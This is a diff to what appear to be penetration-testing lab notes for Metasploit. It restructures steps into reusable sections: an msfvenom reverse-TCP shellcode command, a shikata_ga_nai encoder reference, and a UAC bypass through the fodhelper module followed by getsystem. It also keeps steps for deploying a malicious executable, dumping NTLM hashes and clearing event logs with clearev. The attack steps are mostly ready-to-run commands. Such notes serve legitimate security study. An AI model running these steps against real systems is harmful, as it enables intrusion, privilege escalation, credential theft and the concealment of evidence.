@@ -108,7 +108,9 @@ run vnc
 | `/usr/share/metasploit-framework/tools/exploit/nasm_shell.rb` | Convert assembly language into hex code. |
 | `msfvenom -p windows/shell_reverse_tcp LHOST=[Local IP Address] LPORT=[Listening Port] EXITFUNC=thread -f c -a x86 -b "\x00"` | Generate Windows shell code. |
 
-## General step: Create reverse TCP backdoor
+## General step: Create shikata encoder (Polymorphic XOR Additive Feedback Encoder)
+
+- https://github.com/rapid7/metasploit-framework/blob/master/modules/encoders/x86/shikata_ga_nai.rb
 
 ```bash
 # Create a malicious Windows executable file.
@@ -130,6 +132,32 @@ cp /home/attacker/Desktop/<malicious file> /var/www/html/share/
 sessions -i 1
 ```
 
+## General step: Bypass Windows UAC protection via the FodHelper Registry Key
+
+```bash
+# Background the current session.
+background
+
+# Bypass Windows UAC protection via the FodHelper Registry Key
+use exploit/windows/local/bypassuac_fodhelper
+
+# 1 is the current Meterpreter session which is running in the background.
+set session 1
+
+# Check if the settings are correct:
+show options
+
+set LHOST 10.10.1.13
+
+# 0 indicates nothing, but the Exploit Target ID.
+set TARGET 0
+exploit
+
+# Elevate previleges
+getsystem -t 1
+getuid
+```
+
 ## Escalate Privileges using Privilege Escalation Tools and Exploit Client-Side Vulnerabilities
 
 Hacking by the following tools:
@@ -137,7 +165,7 @@ Hacking by the following tools:
 - https://github.com/GhostPack/Seatbelt
 
 ```bash
-# Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "Exploit.exe".
+# Follow "General step: Create shikata encoder" and deploy malicious file called "Exploit.exe".
 
 # Check user ID
 getuid
@@ -165,32 +193,10 @@ Seatbelt.exe -group=user
 Seatbelt.exe -group=misc
 exit
 
-# Moves the current Meterpreter session to the background.
-background
-
-# Bypass Windows UAC protection via the FodHelper Registry Key.
-use exploit/windows/local/bypassuac_fodhelper
-
-# 1 is the current Meterpreter session which is running in the background.
-set SESSION 1
-
-# Set and configure a payload
-set payload windows/meterpreter/reverse_tcp
-
-# Check if the settings are correct:
+# Follow "General step: Bypass Windows UAC protection via the FodHelper Registry Key"
+# Check if the settings are correct at "show options" step:
 # EXITFUNC -> process
 # LPORT -> 4444
-show options
-
-set LHOST 10.10.1.13
-
-# 0 indicates nothing, but the Exploit Target ID.
-set TARGET 0
-exploit 
-
-# Elevate privileges
-getsystem -t 1
-getuid
 
 # Extracts the NTLM hashes
 run post/windows/gather/smart_hashdump
@@ -204,7 +210,7 @@ clearev
 ```bash
 # Prepare "C:\Users\Admin\Downloads\Secret.txt" with secret content on Windows 11.
 
-# Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "Backdoor.exe".
+# Follow "General step: Create shikata encoder" and deploy malicious file called "Backdoor.exe".
 # Make sure that both the "Backdoor.exe" and "Secret.txt" files are stored in the same directory (here, "Downloads").
 
 # Collect target system information
@@ -299,20 +305,7 @@ run
 sysinfo
 getuid
 
-# Background the current session.
-background
-
-# Bypass Windows UAC protection via the FodHelper Registry Key
-use exploit/windows/local/bypassuac_fodhelper
-set session 1
-show options
-set LHOST 10.10.1.13
-set TARGET 0
-exploit
-
-# Elevate previleges
-getsystem -t 1
-getuid
+# Follow "General step: Bypass Windows UAC protection via the FodHelper Registry Key"
 
 # Background the current session.
 background
